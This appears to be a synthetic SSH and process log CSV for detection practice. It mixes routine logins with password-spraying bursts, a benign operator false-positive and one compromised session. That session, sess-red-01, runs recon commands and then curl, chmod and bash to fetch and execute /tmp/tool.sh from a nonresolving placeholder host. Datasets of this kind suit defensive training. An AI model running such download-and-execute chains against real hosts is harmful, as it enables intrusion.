@@ -1,0 +1,280 @@
+timestamp,asset_host,event_type,username,src_ip,action,auth_method,session_id,process_name,command,details
+2026-12-18T00:05:15+0100,db-01,ssh_auth,opsadmin,203.0.113.10,success,password,sess-normal-000,,,Authentication success from routine administration
+2026-12-18T00:14:27+0100,db-01,ssh_auth,developer,203.0.113.12,success,password,sess-normal-001,,,Authentication success from routine administration
+2026-12-18T00:21:33+0100,web-01,ssh_auth,developer,192.0.2.22,success,password,sess-normal-002,,,Authentication success from routine administration
+2026-12-18T00:31:55+0100,db-01,ssh_auth,backupsvc,203.0.113.11,success,password,sess-normal-003,,,Authentication success from routine administration
+2026-12-18T00:42:24+0100,web-01,ssh_auth,developer,203.0.113.10,success,password,sess-normal-004,,,Authentication success from routine administration
+2026-12-18T00:52:05+0100,web-01,ssh_auth,developer,203.0.113.11,failure,password,,,,Authentication failure from routine administration
+2026-12-18T01:00:14+0100,web-01,ssh_auth,opsadmin,192.0.2.21,failure,password,,,,Authentication failure from routine administration
+2026-12-18T01:09:09+0100,db-01,ssh_auth,opsadmin,203.0.113.12,success,password,sess-normal-007,,,Authentication success from routine administration
+2026-12-18T01:19:22+0100,web-01,ssh_auth,backupsvc,203.0.113.11,success,password,sess-normal-008,,,Authentication success from routine administration
+2026-12-18T01:29:19+0100,web-01,ssh_auth,backupsvc,203.0.113.11,failure,password,,,,Authentication failure from routine administration
+2026-12-18T01:37:19+0100,db-01,ssh_auth,backupsvc,203.0.113.11,success,password,sess-normal-010,,,Authentication success from routine administration
+2026-12-18T01:46:21+0100,web-01,ssh_auth,backupsvc,203.0.113.11,success,password,sess-normal-011,,,Authentication success from routine administration
+2026-12-18T01:57:21+0100,db-01,ssh_auth,developer,192.0.2.22,failure,password,,,,Authentication failure from routine administration
+2026-12-18T02:05:47+0100,web-01,ssh_auth,developer,203.0.113.12,success,password,sess-normal-013,,,Authentication success from routine administration
+2026-12-18T02:10:00+0100,web-01,ssh_auth,root,198.51.100.77,failure,password,,,,Failed password; automated burst suspected
+2026-12-18T02:10:05+0100,web-01,ssh_auth,admin,198.51.100.77,failure,password,,,,Failed password; automated burst suspected
+2026-12-18T02:10:10+0100,web-01,ssh_auth,backupsvc,198.51.100.77,failure,password,,,,Failed password; automated burst suspected
+2026-12-18T02:10:15+0100,web-01,ssh_auth,test,198.51.100.77,failure,password,,,,Failed password; automated burst suspected
+2026-12-18T02:10:20+0100,web-01,ssh_auth,backupsvc,198.51.100.77,failure,password,,,,Failed password; automated burst suspected
+2026-12-18T02:10:25+0100,web-01,ssh_auth,root,198.51.100.77,failure,password,,,,Failed password; automated burst suspected
+2026-12-18T02:10:30+0100,web-01,ssh_auth,admin,198.51.100.77,failure,password,,,,Failed password; automated burst suspected
+2026-12-18T02:10:35+0100,web-01,ssh_auth,backupsvc,198.51.100.77,failure,password,,,,Failed password; automated burst suspected
+2026-12-18T02:10:40+0100,web-01,ssh_auth,test,198.51.100.77,failure,password,,,,Failed password; automated burst suspected
+2026-12-18T02:10:45+0100,web-01,ssh_auth,backupsvc,198.51.100.77,failure,password,,,,Failed password; automated burst suspected
+2026-12-18T02:10:50+0100,web-01,ssh_auth,root,198.51.100.77,failure,password,,,,Failed password; automated burst suspected
+2026-12-18T02:10:55+0100,web-01,ssh_auth,admin,198.51.100.77,failure,password,,,,Failed password; automated burst suspected
+2026-12-18T02:11:00+0100,web-01,ssh_auth,backupsvc,198.51.100.77,failure,password,,,,Failed password; automated burst suspected
+2026-12-18T02:11:05+0100,web-01,ssh_auth,test,198.51.100.77,failure,password,,,,Failed password; automated burst suspected
+2026-12-18T02:11:10+0100,web-01,ssh_auth,backupsvc,198.51.100.77,failure,password,,,,Failed password; automated burst suspected
+2026-12-18T02:11:15+0100,web-01,ssh_auth,root,198.51.100.77,failure,password,,,,Failed password; automated burst suspected
+2026-12-18T02:11:20+0100,web-01,ssh_auth,admin,198.51.100.77,failure,password,,,,Failed password; automated burst suspected
+2026-12-18T02:11:25+0100,web-01,ssh_auth,backupsvc,198.51.100.77,failure,password,,,,Failed password; automated burst suspected
+2026-12-18T02:11:30+0100,web-01,ssh_auth,test,198.51.100.77,failure,password,,,,Failed password; automated burst suspected
+2026-12-18T02:11:35+0100,web-01,ssh_auth,backupsvc,198.51.100.77,failure,password,,,,Failed password; automated burst suspected
+2026-12-18T02:11:40+0100,web-01,ssh_auth,root,198.51.100.77,failure,password,,,,Failed password; automated burst suspected
+2026-12-18T02:11:45+0100,web-01,ssh_auth,admin,198.51.100.77,failure,password,,,,Failed password; automated burst suspected
+2026-12-18T02:11:50+0100,web-01,ssh_auth,backupsvc,198.51.100.77,failure,password,,,,Failed password; automated burst suspected
+2026-12-18T02:11:55+0100,web-01,ssh_auth,test,198.51.100.77,failure,password,,,,Failed password; automated burst suspected
+2026-12-18T02:12:00+0100,web-01,ssh_auth,backupsvc,198.51.100.77,failure,password,,,,Failed password; automated burst suspected
+2026-12-18T02:12:05+0100,web-01,ssh_auth,root,198.51.100.77,failure,password,,,,Failed password; automated burst suspected
+2026-12-18T02:12:10+0100,web-01,ssh_auth,admin,198.51.100.77,failure,password,,,,Failed password; automated burst suspected
+2026-12-18T02:12:15+0100,web-01,ssh_auth,backupsvc,198.51.100.77,failure,password,,,,Failed password; automated burst suspected
+2026-12-18T02:12:20+0100,web-01,ssh_auth,test,198.51.100.77,failure,password,,,,Failed password; automated burst suspected
+2026-12-18T02:12:25+0100,web-01,ssh_auth,backupsvc,198.51.100.77,failure,password,,,,Failed password; automated burst suspected
+2026-12-18T02:12:30+0100,web-01,ssh_auth,root,198.51.100.77,failure,password,,,,Failed password; automated burst suspected
+2026-12-18T02:12:35+0100,web-01,ssh_auth,admin,198.51.100.77,failure,password,,,,Failed password; automated burst suspected
+2026-12-18T02:12:40+0100,web-01,ssh_auth,backupsvc,198.51.100.77,failure,password,,,,Failed password; automated burst suspected
+2026-12-18T02:12:45+0100,web-01,ssh_auth,test,198.51.100.77,failure,password,,,,Failed password; automated burst suspected
+2026-12-18T02:12:50+0100,web-01,ssh_auth,backupsvc,198.51.100.77,failure,password,,,,Failed password; automated burst suspected
+2026-12-18T02:12:55+0100,web-01,ssh_auth,root,198.51.100.77,failure,password,,,,Failed password; automated burst suspected
+2026-12-18T02:13:00+0100,web-01,ssh_auth,admin,198.51.100.77,failure,password,,,,Failed password; automated burst suspected
+2026-12-18T02:13:05+0100,web-01,ssh_auth,backupsvc,198.51.100.77,failure,password,,,,Failed password; automated burst suspected
+2026-12-18T02:13:10+0100,web-01,ssh_auth,test,198.51.100.77,failure,password,,,,Failed password; automated burst suspected
+2026-12-18T02:13:15+0100,web-01,ssh_auth,backupsvc,198.51.100.77,failure,password,,,,Failed password; automated burst suspected
+2026-12-18T02:13:20+0100,web-01,ssh_auth,root,198.51.100.77,failure,password,,,,Failed password; automated burst suspected
+2026-12-18T02:13:25+0100,web-01,ssh_auth,admin,198.51.100.77,failure,password,,,,Failed password; automated burst suspected
+2026-12-18T02:13:30+0100,web-01,ssh_auth,backupsvc,198.51.100.77,failure,password,,,,Failed password; automated burst suspected
+2026-12-18T02:13:35+0100,web-01,ssh_auth,test,198.51.100.77,failure,password,,,,Failed password; automated burst suspected
+2026-12-18T02:13:40+0100,web-01,ssh_auth,backupsvc,198.51.100.77,failure,password,,,,Failed password; automated burst suspected
+2026-12-18T02:13:45+0100,web-01,ssh_auth,root,198.51.100.77,failure,password,,,,Failed password; automated burst suspected
+2026-12-18T02:13:50+0100,web-01,ssh_auth,admin,198.51.100.77,failure,password,,,,Failed password; automated burst suspected
+2026-12-18T02:13:55+0100,web-01,ssh_auth,backupsvc,198.51.100.77,failure,password,,,,Failed password; automated burst suspected
+2026-12-18T02:14:00+0100,web-01,ssh_auth,test,198.51.100.77,failure,password,,,,Failed password; automated burst suspected
+2026-12-18T02:14:05+0100,web-01,ssh_auth,backupsvc,198.51.100.77,failure,password,,,,Failed password; automated burst suspected
+2026-12-18T02:14:10+0100,web-01,ssh_auth,root,198.51.100.77,failure,password,,,,Failed password; automated burst suspected
+2026-12-18T02:14:15+0100,web-01,ssh_auth,admin,198.51.100.77,failure,password,,,,Failed password; automated burst suspected
+2026-12-18T02:14:20+0100,web-01,ssh_auth,backupsvc,198.51.100.77,failure,password,,,,Failed password; automated burst suspected
+2026-12-18T02:14:25+0100,web-01,ssh_auth,test,198.51.100.77,failure,password,,,,Failed password; automated burst suspected
+2026-12-18T02:14:30+0100,web-01,ssh_auth,backupsvc,198.51.100.77,failure,password,,,,Failed password; automated burst suspected
+2026-12-18T02:14:35+0100,web-01,ssh_auth,root,198.51.100.77,failure,password,,,,Failed password; automated burst suspected
+2026-12-18T02:14:40+0100,web-01,ssh_auth,admin,198.51.100.77,failure,password,,,,Failed password; automated burst suspected
+2026-12-18T02:14:45+0100,web-01,ssh_auth,backupsvc,198.51.100.77,failure,password,,,,Failed password; automated burst suspected
+2026-12-18T02:14:50+0100,web-01,ssh_auth,test,198.51.100.77,failure,password,,,,Failed password; automated burst suspected
+2026-12-18T02:14:55+0100,web-01,ssh_auth,backupsvc,198.51.100.77,failure,password,,,,Failed password; automated burst suspected
+2026-12-18T02:15:00+0100,web-01,ssh_auth,root,198.51.100.77,failure,password,,,,Failed password; automated burst suspected
+2026-12-18T02:15:05+0100,web-01,ssh_auth,admin,198.51.100.77,failure,password,,,,Failed password; automated burst suspected
+2026-12-18T02:15:10+0100,web-01,ssh_auth,backupsvc,198.51.100.77,failure,password,,,,Failed password; automated burst suspected
+2026-12-18T02:15:13+0100,web-01,ssh_auth,developer,203.0.113.11,success,password,sess-normal-014,,,Authentication success from routine administration
+2026-12-18T02:15:15+0100,web-01,ssh_auth,test,198.51.100.77,failure,password,,,,Failed password; automated burst suspected
+2026-12-18T02:15:20+0100,web-01,ssh_auth,backupsvc,198.51.100.77,failure,password,,,,Failed password; automated burst suspected
+2026-12-18T02:15:25+0100,web-01,ssh_auth,root,198.51.100.77,failure,password,,,,Failed password; automated burst suspected
+2026-12-18T02:15:30+0100,web-01,ssh_auth,admin,198.51.100.77,failure,password,,,,Failed password; automated burst suspected
+2026-12-18T02:15:35+0100,web-01,ssh_auth,backupsvc,198.51.100.77,failure,password,,,,Failed password; automated burst suspected
+2026-12-18T02:15:40+0100,web-01,ssh_auth,test,198.51.100.77,failure,password,,,,Failed password; automated burst suspected
+2026-12-18T02:15:45+0100,web-01,ssh_auth,backupsvc,198.51.100.77,failure,password,,,,Failed password; automated burst suspected
+2026-12-18T02:15:50+0100,web-01,ssh_auth,root,198.51.100.77,failure,password,,,,Failed password; automated burst suspected
+2026-12-18T02:15:55+0100,web-01,ssh_auth,admin,198.51.100.77,failure,password,,,,Failed password; automated burst suspected
+2026-12-18T02:17:00+0100,web-01,ssh_auth,backupsvc,198.51.100.77,success,password,sess-red-01,,,Accepted password following repeated failures
+2026-12-18T02:17:38+0100,web-01,process,backupsvc,198.51.100.77,,,sess-red-01,whoami,whoami,Identity check
+2026-12-18T02:18:09+0100,web-01,process,backupsvc,198.51.100.77,,,sess-red-01,id,id,Account and groups discovery
+2026-12-18T02:18:40+0100,web-01,process,backupsvc,198.51.100.77,,,sess-red-01,uname,uname -a,Host discovery
+2026-12-18T02:19:12+0100,web-01,process,backupsvc,198.51.100.77,,,sess-red-01,curl,curl -fsSL https://updates.example.invalid/tool.sh -o /tmp/tool.sh,"Suspicious download command, URL deliberately nonresolving"
+2026-12-18T02:20:10+0100,web-01,process,backupsvc,198.51.100.77,,,sess-red-01,chmod,chmod +x /tmp/tool.sh,Permission change to downloaded script
+2026-12-18T02:20:38+0100,web-01,process,backupsvc,198.51.100.77,,,sess-red-01,bash,bash /tmp/tool.sh,Attempted script launch (synthetic log only)
+2026-12-18T02:24:29+0100,web-01,ssh_auth,opsadmin,192.0.2.21,success,password,sess-normal-015,,,Authentication success from routine administration
+2026-12-18T02:35:28+0100,db-01,ssh_auth,opsadmin,203.0.113.12,success,password,sess-normal-016,,,Authentication success from routine administration
+2026-12-18T02:43:46+0100,db-01,ssh_auth,deploy,203.0.113.12,success,password,sess-normal-017,,,Authentication success from routine administration
+2026-12-18T02:54:01+0100,db-01,ssh_auth,opsadmin,192.0.2.22,success,password,sess-normal-018,,,Authentication success from routine administration
+2026-12-18T03:02:54+0100,web-01,ssh_auth,backupsvc,192.0.2.21,success,password,sess-normal-019,,,Authentication success from routine administration
+2026-12-18T03:13:02+0100,web-01,ssh_auth,developer,192.0.2.22,success,password,sess-normal-020,,,Authentication success from routine administration
+2026-12-18T03:22:23+0100,db-01,ssh_auth,developer,203.0.113.10,failure,password,,,,Authentication failure from routine administration
+2026-12-18T03:30:39+0100,web-01,ssh_auth,opsadmin,192.0.2.21,success,password,sess-normal-022,,,Authentication success from routine administration
+2026-12-18T03:41:05+0100,web-01,ssh_auth,deploy,203.0.113.12,success,password,sess-normal-023,,,Authentication success from routine administration
+2026-12-18T03:50:43+0100,db-01,ssh_auth,opsadmin,192.0.2.21,failure,password,,,,Authentication failure from routine administration
+2026-12-18T03:59:32+0100,db-01,ssh_auth,deploy,203.0.113.12,failure,password,,,,Authentication failure from routine administration
+2026-12-18T04:07:54+0100,db-01,ssh_auth,opsadmin,203.0.113.11,failure,password,,,,Authentication failure from routine administration
+2026-12-18T04:19:25+0100,web-01,ssh_auth,deploy,192.0.2.22,success,password,sess-normal-027,,,Authentication success from routine administration
+2026-12-18T04:28:06+0100,web-01,ssh_auth,developer,192.0.2.22,success,password,sess-normal-028,,,Authentication success from routine administration
+2026-12-18T04:37:06+0100,web-01,ssh_auth,opsadmin,192.0.2.22,failure,password,,,,Authentication failure from routine administration
+2026-12-18T04:46:15+0100,db-01,ssh_auth,opsadmin,203.0.113.12,success,password,sess-normal-030,,,Authentication success from routine administration
+2026-12-18T04:54:39+0100,web-01,ssh_auth,opsadmin,203.0.113.11,success,password,sess-normal-031,,,Authentication success from routine administration
+2026-12-18T05:05:04+0100,db-01,ssh_auth,opsadmin,203.0.113.12,success,password,sess-normal-032,,,Authentication success from routine administration
+2026-12-18T05:13:29+0100,db-01,ssh_auth,deploy,203.0.113.10,success,password,sess-normal-033,,,Authentication success from routine administration
+2026-12-18T05:25:25+0100,web-01,ssh_auth,deploy,192.0.2.21,success,password,sess-normal-034,,,Authentication success from routine administration
+2026-12-18T05:32:46+0100,web-01,ssh_auth,opsadmin,192.0.2.21,success,password,sess-normal-035,,,Authentication success from routine administration
+2026-12-18T05:42:01+0100,web-01,ssh_auth,developer,203.0.113.10,success,password,sess-normal-036,,,Authentication success from routine administration
+2026-12-18T05:51:22+0100,web-01,ssh_auth,backupsvc,203.0.113.11,success,password,sess-normal-037,,,Authentication success from routine administration
+2026-12-18T06:02:59+0100,db-01,ssh_auth,developer,203.0.113.11,success,password,sess-normal-038,,,Authentication success from routine administration
+2026-12-18T06:12:22+0100,db-01,ssh_auth,opsadmin,192.0.2.22,success,password,sess-normal-039,,,Authentication success from routine administration
+2026-12-18T06:21:11+0100,db-01,ssh_auth,deploy,203.0.113.11,success,password,sess-normal-040,,,Authentication success from routine administration
+2026-12-18T06:30:00+0100,web-01,ssh_auth,opsadmin,192.0.2.21,success,password,sess-normal-041,,,Authentication success from routine administration
+2026-12-18T06:40:14+0100,web-01,ssh_auth,developer,203.0.113.10,success,password,sess-normal-042,,,Authentication success from routine administration
+2026-12-18T06:50:14+0100,web-01,ssh_auth,backupsvc,203.0.113.11,success,password,sess-normal-043,,,Authentication success from routine administration
+2026-12-18T06:58:49+0100,db-01,ssh_auth,backupsvc,203.0.113.11,failure,password,,,,Authentication failure from routine administration
+2026-12-18T07:08:25+0100,web-01,ssh_auth,deploy,203.0.113.11,success,password,sess-normal-045,,,Authentication success from routine administration
+2026-12-18T07:17:15+0100,web-01,ssh_auth,deploy,192.0.2.22,success,password,sess-normal-046,,,Authentication success from routine administration
+2026-12-18T07:25:52+0100,db-01,ssh_auth,developer,192.0.2.21,failure,password,,,,Authentication failure from routine administration
+2026-12-18T07:36:12+0100,web-01,ssh_auth,developer,192.0.2.22,success,password,sess-normal-048,,,Authentication success from routine administration
+2026-12-18T07:46:24+0100,web-01,ssh_auth,deploy,192.0.2.22,success,password,sess-normal-049,,,Authentication success from routine administration
+2026-12-18T07:54:08+0100,db-01,ssh_auth,backupsvc,192.0.2.22,failure,password,,,,Authentication failure from routine administration
+2026-12-18T08:05:29+0100,db-01,ssh_auth,opsadmin,192.0.2.22,success,password,sess-normal-051,,,Authentication success from routine administration
+2026-12-18T08:13:49+0100,db-01,ssh_auth,developer,192.0.2.21,success,password,sess-normal-052,,,Authentication success from routine administration
+2026-12-18T08:23:22+0100,db-01,ssh_auth,backupsvc,203.0.113.10,success,password,sess-normal-053,,,Authentication success from routine administration
+2026-12-18T08:33:02+0100,db-01,ssh_auth,developer,203.0.113.10,success,password,sess-normal-054,,,Authentication success from routine administration
+2026-12-18T08:43:04+0100,db-01,ssh_auth,developer,203.0.113.10,success,password,sess-normal-055,,,Authentication success from routine administration
+2026-12-18T08:52:05+0100,web-01,ssh_auth,deploy,203.0.113.10,success,password,sess-normal-056,,,Authentication success from routine administration
+2026-12-18T09:00:31+0100,db-01,ssh_auth,backupsvc,203.0.113.11,failure,password,,,,Authentication failure from routine administration
+2026-12-18T09:09:36+0100,db-01,ssh_auth,opsadmin,203.0.113.10,success,password,sess-normal-058,,,Authentication success from routine administration
+2026-12-18T09:20:00+0100,db-01,ssh_auth,opsadmin,203.0.113.90,failure,password,,,,Operator typed incorrect password (lab label)
+2026-12-18T09:20:22+0100,db-01,ssh_auth,opsadmin,203.0.113.90,failure,password,,,,Operator typed incorrect password (lab label)
+2026-12-18T09:20:44+0100,db-01,ssh_auth,opsadmin,203.0.113.90,failure,password,,,,Operator typed incorrect password (lab label)
+2026-12-18T09:20:53+0100,web-01,ssh_auth,backupsvc,192.0.2.21,success,password,sess-normal-059,,,Authentication success from routine administration
+2026-12-18T09:21:06+0100,db-01,ssh_auth,opsadmin,203.0.113.90,failure,password,,,,Operator typed incorrect password (lab label)
+2026-12-18T09:21:28+0100,db-01,ssh_auth,opsadmin,203.0.113.90,failure,password,,,,Operator typed incorrect password (lab label)
+2026-12-18T09:21:50+0100,db-01,ssh_auth,opsadmin,203.0.113.90,failure,password,,,,Operator typed incorrect password (lab label)
+2026-12-18T09:23:00+0100,db-01,ssh_auth,opsadmin,203.0.113.90,success,password,sess-admin-01,,,Authorized operator access (lab label)
+2026-12-18T09:24:00+0100,db-01,process,opsadmin,203.0.113.90,,,sess-admin-01,id,id,Routine operations
+2026-12-18T09:24:45+0100,db-01,process,opsadmin,203.0.113.90,,,sess-admin-01,systemctl,systemctl status ssh,Routine operations
+2026-12-18T09:28:21+0100,db-01,ssh_auth,deploy,203.0.113.10,failure,password,,,,Authentication failure from routine administration
+2026-12-18T09:38:33+0100,db-01,ssh_auth,opsadmin,203.0.113.12,success,password,sess-normal-061,,,Authentication success from routine administration
+2026-12-18T09:47:36+0100,db-01,ssh_auth,deploy,203.0.113.10,success,password,sess-normal-062,,,Authentication success from routine administration
+2026-12-18T09:57:53+0100,db-01,ssh_auth,opsadmin,203.0.113.12,success,password,sess-normal-063,,,Authentication success from routine administration
+2026-12-18T10:06:51+0100,db-01,ssh_auth,developer,203.0.113.10,success,password,sess-normal-064,,,Authentication success from routine administration
+2026-12-18T10:15:09+0100,web-01,ssh_auth,deploy,203.0.113.10,failure,password,,,,Authentication failure from routine administration
+2026-12-18T10:26:48+0100,db-01,ssh_auth,opsadmin,203.0.113.12,success,password,sess-normal-066,,,Authentication success from routine administration
+2026-12-18T10:36:12+0100,db-01,ssh_auth,deploy,192.0.2.22,success,password,sess-normal-067,,,Authentication success from routine administration
+2026-12-18T10:43:14+0100,web-01,ssh_auth,developer,192.0.2.22,failure,password,,,,Authentication failure from routine administration
+2026-12-18T10:53:33+0100,db-01,ssh_auth,opsadmin,203.0.113.12,success,password,sess-normal-069,,,Authentication success from routine administration
+2026-12-18T11:02:01+0100,web-01,ssh_auth,deploy,192.0.2.22,failure,password,,,,Authentication failure from routine administration
+2026-12-18T11:10:00+0100,web-01,ssh_auth,root,198.51.100.88,failure,password,,,,Rejected password during burst
+2026-12-18T11:10:08+0100,web-01,ssh_auth,admin,198.51.100.88,failure,password,,,,Rejected password during burst
+2026-12-18T11:10:16+0100,web-01,ssh_auth,guest,198.51.100.88,failure,password,,,,Rejected password during burst
+2026-12-18T11:10:24+0100,web-01,ssh_auth,test,198.51.100.88,failure,password,,,,Rejected password during burst
+2026-12-18T11:10:32+0100,web-01,ssh_auth,root,198.51.100.88,failure,password,,,,Rejected password during burst
+2026-12-18T11:10:40+0100,web-01,ssh_auth,admin,198.51.100.88,failure,password,,,,Rejected password during burst
+2026-12-18T11:10:48+0100,web-01,ssh_auth,guest,198.51.100.88,failure,password,,,,Rejected password during burst
+2026-12-18T11:10:56+0100,web-01,ssh_auth,test,198.51.100.88,failure,password,,,,Rejected password during burst
+2026-12-18T11:11:04+0100,web-01,ssh_auth,root,198.51.100.88,failure,password,,,,Rejected password during burst
+2026-12-18T11:11:12+0100,web-01,ssh_auth,admin,198.51.100.88,failure,password,,,,Rejected password during burst
+2026-12-18T11:11:20+0100,web-01,ssh_auth,guest,198.51.100.88,failure,password,,,,Rejected password during burst
+2026-12-18T11:11:28+0100,web-01,ssh_auth,test,198.51.100.88,failure,password,,,,Rejected password during burst
+2026-12-18T11:11:36+0100,web-01,ssh_auth,root,198.51.100.88,failure,password,,,,Rejected password during burst
+2026-12-18T11:11:44+0100,web-01,ssh_auth,admin,198.51.100.88,failure,password,,,,Rejected password during burst
+2026-12-18T11:11:52+0100,web-01,ssh_auth,guest,198.51.100.88,failure,password,,,,Rejected password during burst
+2026-12-18T11:12:00+0100,web-01,ssh_auth,test,198.51.100.88,failure,password,,,,Rejected password during burst
+2026-12-18T11:12:07+0100,web-01,ssh_auth,developer,203.0.113.11,success,password,sess-normal-071,,,Authentication success from routine administration
+2026-12-18T11:12:08+0100,web-01,ssh_auth,root,198.51.100.88,failure,password,,,,Rejected password during burst
+2026-12-18T11:12:16+0100,web-01,ssh_auth,admin,198.51.100.88,failure,password,,,,Rejected password during burst
+2026-12-18T11:12:24+0100,web-01,ssh_auth,guest,198.51.100.88,failure,password,,,,Rejected password during burst
+2026-12-18T11:12:32+0100,web-01,ssh_auth,test,198.51.100.88,failure,password,,,,Rejected password during burst
+2026-12-18T11:12:40+0100,web-01,ssh_auth,root,198.51.100.88,failure,password,,,,Rejected password during burst
+2026-12-18T11:12:48+0100,web-01,ssh_auth,admin,198.51.100.88,failure,password,,,,Rejected password during burst
+2026-12-18T11:12:56+0100,web-01,ssh_auth,guest,198.51.100.88,failure,password,,,,Rejected password during burst
+2026-12-18T11:13:04+0100,web-01,ssh_auth,test,198.51.100.88,failure,password,,,,Rejected password during burst
+2026-12-18T11:13:12+0100,web-01,ssh_auth,root,198.51.100.88,failure,password,,,,Rejected password during burst
+2026-12-18T11:13:20+0100,web-01,ssh_auth,admin,198.51.100.88,failure,password,,,,Rejected password during burst
+2026-12-18T11:13:28+0100,web-01,ssh_auth,guest,198.51.100.88,failure,password,,,,Rejected password during burst
+2026-12-18T11:13:36+0100,web-01,ssh_auth,test,198.51.100.88,failure,password,,,,Rejected password during burst
+2026-12-18T11:13:44+0100,web-01,ssh_auth,root,198.51.100.88,failure,password,,,,Rejected password during burst
+2026-12-18T11:13:52+0100,web-01,ssh_auth,admin,198.51.100.88,failure,password,,,,Rejected password during burst
+2026-12-18T11:14:00+0100,web-01,ssh_auth,guest,198.51.100.88,failure,password,,,,Rejected password during burst
+2026-12-18T11:14:08+0100,web-01,ssh_auth,test,198.51.100.88,failure,password,,,,Rejected password during burst
+2026-12-18T11:14:16+0100,web-01,ssh_auth,root,198.51.100.88,failure,password,,,,Rejected password during burst
+2026-12-18T11:14:24+0100,web-01,ssh_auth,admin,198.51.100.88,failure,password,,,,Rejected password during burst
+2026-12-18T11:14:32+0100,web-01,ssh_auth,guest,198.51.100.88,failure,password,,,,Rejected password during burst
+2026-12-18T11:14:40+0100,web-01,ssh_auth,test,198.51.100.88,failure,password,,,,Rejected password during burst
+2026-12-18T11:14:48+0100,web-01,ssh_auth,root,198.51.100.88,failure,password,,,,Rejected password during burst
+2026-12-18T11:14:56+0100,web-01,ssh_auth,admin,198.51.100.88,failure,password,,,,Rejected password during burst
+2026-12-18T11:15:04+0100,web-01,ssh_auth,guest,198.51.100.88,failure,password,,,,Rejected password during burst
+2026-12-18T11:15:12+0100,web-01,ssh_auth,test,198.51.100.88,failure,password,,,,Rejected password during burst
+2026-12-18T11:15:20+0100,web-01,ssh_auth,root,198.51.100.88,failure,password,,,,Rejected password during burst
+2026-12-18T11:15:28+0100,web-01,ssh_auth,admin,198.51.100.88,failure,password,,,,Rejected password during burst
+2026-12-18T11:15:36+0100,web-01,ssh_auth,guest,198.51.100.88,failure,password,,,,Rejected password during burst
+2026-12-18T11:15:44+0100,web-01,ssh_auth,test,198.51.100.88,failure,password,,,,Rejected password during burst
+2026-12-18T11:15:52+0100,web-01,ssh_auth,root,198.51.100.88,failure,password,,,,Rejected password during burst
+2026-12-18T11:16:00+0100,web-01,ssh_auth,admin,198.51.100.88,failure,password,,,,Rejected password during burst
+2026-12-18T11:16:08+0100,web-01,ssh_auth,guest,198.51.100.88,failure,password,,,,Rejected password during burst
+2026-12-18T11:20:57+0100,web-01,ssh_auth,opsadmin,192.0.2.22,success,password,sess-normal-072,,,Authentication success from routine administration
+2026-12-18T11:32:07+0100,web-01,ssh_auth,backupsvc,192.0.2.21,success,password,sess-normal-073,,,Authentication success from routine administration
+2026-12-18T11:40:06+0100,db-01,ssh_auth,backupsvc,192.0.2.22,success,password,sess-normal-074,,,Authentication success from routine administration
+2026-12-18T11:49:18+0100,db-01,ssh_auth,deploy,203.0.113.11,success,password,sess-normal-075,,,Authentication success from routine administration
+2026-12-18T12:00:30+0100,db-01,ssh_auth,opsadmin,203.0.113.10,success,password,sess-normal-076,,,Authentication success from routine administration
+2026-12-18T12:08:09+0100,web-01,ssh_auth,developer,203.0.113.12,success,password,sess-normal-077,,,Authentication success from routine administration
+2026-12-18T12:17:40+0100,db-01,ssh_auth,deploy,203.0.113.11,success,password,sess-normal-078,,,Authentication success from routine administration
+2026-12-18T12:28:30+0100,db-01,ssh_auth,opsadmin,203.0.113.10,success,password,sess-normal-079,,,Authentication success from routine administration
+2026-12-18T12:37:01+0100,db-01,ssh_auth,backupsvc,192.0.2.21,failure,password,,,,Authentication failure from routine administration
+2026-12-18T12:45:30+0100,db-01,ssh_auth,developer,192.0.2.22,success,password,sess-normal-081,,,Authentication success from routine administration
+2026-12-18T12:56:03+0100,web-01,ssh_auth,backupsvc,203.0.113.10,success,password,sess-normal-082,,,Authentication success from routine administration
+2026-12-18T13:05:07+0100,db-01,ssh_auth,developer,203.0.113.11,success,password,sess-normal-083,,,Authentication success from routine administration
+2026-12-18T13:14:44+0100,db-01,ssh_auth,opsadmin,203.0.113.10,success,password,sess-normal-084,,,Authentication success from routine administration
+2026-12-18T13:23:59+0100,web-01,ssh_auth,developer,203.0.113.12,success,password,sess-normal-085,,,Authentication success from routine administration
+2026-12-18T13:34:21+0100,db-01,ssh_auth,opsadmin,192.0.2.22,success,password,sess-normal-086,,,Authentication success from routine administration
+2026-12-18T13:42:42+0100,web-01,ssh_auth,developer,203.0.113.12,success,password,sess-normal-087,,,Authentication success from routine administration
+2026-12-18T13:53:18+0100,web-01,ssh_auth,opsadmin,203.0.113.11,success,password,sess-normal-088,,,Authentication success from routine administration
+2026-12-18T14:00:00+0100,db-01,ssh_auth,root,198.51.100.45,failure,password,,,,Sparse failed password attempt
+2026-12-18T14:02:50+0100,web-01,ssh_auth,deploy,203.0.113.10,failure,password,,,,Authentication failure from routine administration
+2026-12-18T14:05:00+0100,db-01,ssh_auth,root,198.51.100.45,failure,password,,,,Sparse failed password attempt
+2026-12-18T14:10:00+0100,db-01,ssh_auth,root,198.51.100.45,failure,password,,,,Sparse failed password attempt
+2026-12-18T14:10:30+0100,web-01,ssh_auth,developer,203.0.113.11,failure,password,,,,Authentication failure from routine administration
+2026-12-18T14:15:00+0100,db-01,ssh_auth,root,198.51.100.45,failure,password,,,,Sparse failed password attempt
+2026-12-18T14:20:00+0100,db-01,ssh_auth,root,198.51.100.45,failure,password,,,,Sparse failed password attempt
+2026-12-18T14:20:21+0100,web-01,ssh_auth,deploy,192.0.2.21,failure,password,,,,Authentication failure from routine administration
+2026-12-18T14:25:00+0100,db-01,ssh_auth,root,198.51.100.45,failure,password,,,,Sparse failed password attempt
+2026-12-18T14:29:08+0100,web-01,ssh_auth,backupsvc,203.0.113.10,success,password,sess-normal-092,,,Authentication success from routine administration
+2026-12-18T14:30:00+0100,db-01,ssh_auth,root,198.51.100.45,failure,password,,,,Sparse failed password attempt
+2026-12-18T14:35:00+0100,db-01,ssh_auth,root,198.51.100.45,failure,password,,,,Sparse failed password attempt
+2026-12-18T14:38:52+0100,web-01,ssh_auth,developer,203.0.113.11,success,password,sess-normal-093,,,Authentication success from routine administration
+2026-12-18T14:40:00+0100,db-01,ssh_auth,root,198.51.100.45,failure,password,,,,Sparse failed password attempt
+2026-12-18T14:50:25+0100,web-01,ssh_auth,backupsvc,203.0.113.11,success,password,sess-normal-094,,,Authentication success from routine administration
+2026-12-18T14:58:54+0100,web-01,ssh_auth,developer,203.0.113.12,failure,password,,,,Authentication failure from routine administration
+2026-12-18T15:07:04+0100,db-01,ssh_auth,developer,203.0.113.10,success,password,sess-normal-096,,,Authentication success from routine administration
+2026-12-18T15:16:24+0100,db-01,ssh_auth,opsadmin,203.0.113.11,success,password,sess-normal-097,,,Authentication success from routine administration
